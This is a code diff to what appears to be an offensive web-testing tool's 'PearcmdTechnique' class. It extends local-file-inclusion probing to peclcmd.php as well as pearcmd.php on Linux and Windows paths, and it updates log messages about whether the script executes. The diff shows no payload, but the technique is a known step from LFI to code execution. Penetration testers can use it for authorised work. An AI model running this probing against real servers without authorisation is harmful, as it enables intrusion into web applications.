@@ -43,6 +43,8 @@ class PearcmdTechnique(BaseTechnique):
     PEARCMD_PATHS_LINUX = [
         '/usr/local/lib/php/pearcmd.php',
         '/usr/share/pear/pearcmd.php',
+        '/usr/local/lib/php/peclcmd.php',
+        '/usr/share/pear/peclcmd.php',
     ]
 
     PEARCMD_PATHS_WINDOWS = [
@@ -50,6 +52,10 @@ class PearcmdTechnique(BaseTechnique):
         'D:/xampp/php/pear/pearcmd.php',
         'C:/php/pear/pearcmd.php',
         'C:/php8/pear/pearcmd.php',
+        'C:/xampp/php/pear/peclcmd.php',
+        'D:/xampp/php/pear/peclcmd.php',
+        'C:/php/pear/peclcmd.php',
+        'C:/php8/pear/peclcmd.php',
     ]
 
     CONFIG_CREATE_DIRS_LINUX = [
@@ -91,7 +97,7 @@ class PearcmdTechnique(BaseTechnique):
         if self.config.backend_app not in ('php', 'all'):
             return None
 
-        msg = "testing pearcmd.php LFI exploitation"
+        msg = "testing pearcmd/peclcmd.php LFI exploitation"
         if self._should_skip(msg):
             return None
         self.logger.info(msg)
@@ -190,8 +196,9 @@ class PearcmdTechnique(BaseTechnique):
                 if ext and probe_path.endswith(ext):
                     probe_path = probe_path[:-len(ext)]
                 depth_info = f" (depth {depth})" if depth else ''
+                cmd_name = 'peclcmd.php' if 'peclcmd' in path else 'pearcmd.php'
                 self.logger.info(
-                    f"testing pearcmd.php at '{probe_path}'{depth_info}")
+                    f"testing {cmd_name} at '{probe_path}'{depth_info}")
 
                 found = self._probe_pearcmd(
                     probe_path, parts, injection_index, http_method)
@@ -201,7 +208,7 @@ class PearcmdTechnique(BaseTechnique):
                     self._pearcmd_depth = depth
                     return probe_path
 
-        self.logger.info("pearcmd.php not found or not executable")
+        self.logger.info("pearcmd/peclcmd.php not found or not executable")
 
     def _probe_pearcmd(self, path, parts, injection_index,
                        http_method):
@@ -223,14 +230,16 @@ class PearcmdTechnique(BaseTechnique):
             body = resp.body.lower()
 
             if any(kw in body for kw in self._EXEC_KEYWORDS):
+                cmd_name = 'peclcmd.php' if 'peclcmd' in path else 'pearcmd.php'
                 self.logger.info(
-                    f"pearcmd.php found and executable at '{path}'",
+                    f"{cmd_name} found and executable at '{path}'",
                     bold=True)
                 return True
 
             if any(kw in body for kw in self._SOURCE_KEYWORDS):
+                cmd_name = 'peclcmd.php' if 'peclcmd' in path else 'pearcmd.php'
                 self.logger.info(
-                    f"pearcmd.php exists at '{path}' but is "
+                    f"{cmd_name} exists at '{path}' but is "
                     f"read-only (source code displayed, not executed)")
                 return False
 
